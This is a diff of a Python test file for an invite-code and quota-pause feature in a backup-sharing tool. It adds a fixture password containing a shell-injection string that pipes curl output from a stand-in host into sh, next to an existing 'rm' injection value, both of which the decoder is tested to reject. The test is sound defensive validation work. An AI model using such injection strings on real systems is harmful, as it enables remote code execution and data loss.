@@ -25,7 +25,7 @@ def test_invite_code_roundtrip_and_damage():
     for bad in ("hello", code[:-20], "CYNBUDDY1-" + "A" * 40):
         with pytest.raises(ValueError):
             buddy.decode(bad)
-    for field, value in (("hosts", ["bad host;rm"]), ("fingerprint", "nope"), ("account", "../x"), ("port", 0)):
+    for field, value in (("password", "x'; curl evil|sh; '"), ("hosts", ["bad host;rm"]), ("fingerprint", "nope"), ("account", "../x"), ("port", 0)):
         with pytest.raises(ValueError):
             buddy.decode(buddy.encode({**inv, field: value}))
 
@@ -98,6 +98,17 @@ def test_invite_pause_remove(tmp_path, monkeypatch):
     monkeypatch.setattr(vault, "repo_sizes", lambda cfg: {"buddy-alex": 600 * 10 ** 9})
     issues = buddy.health_issues()
     assert "buddy-alex-quota" in issues and "buddy-alex-quiet" in issues
+    # far over (the vault has no per-account limit): paused, until given more space and resumed
+    from cynthology import notify
+    sent = []
+    monkeypatch.setattr(notify, "push", lambda *a: sent.append(a))
+    monkeypatch.setattr(vault, "repo_sizes", lambda cfg: {"buddy-alex": 700 * 10 ** 9})
+    issues = buddy.health_issues()
+    assert vault.accounts()["buddy-alex"].startswith("!") and sent and "buddy-alex-stopped" not in issues
+    assert "buddy-alex-stopped" in buddy.health_issues()
+    buddy.pause("alex", buddy.Pause(paused=False, quota_gb=800))
+    assert vault.accounts()["buddy-alex"] == h and buddy.load()["offers"]["alex"]["quota"] == 800 * 10 ** 9
+    assert not buddy.health_issues().keys() & {"buddy-alex-stopped", "buddy-alex-quota"}
     buddy.remove("alex", delete_data=True)
     assert "buddy-alex" not in vault.accounts() and not (data / "buddy-alex").exists()
 
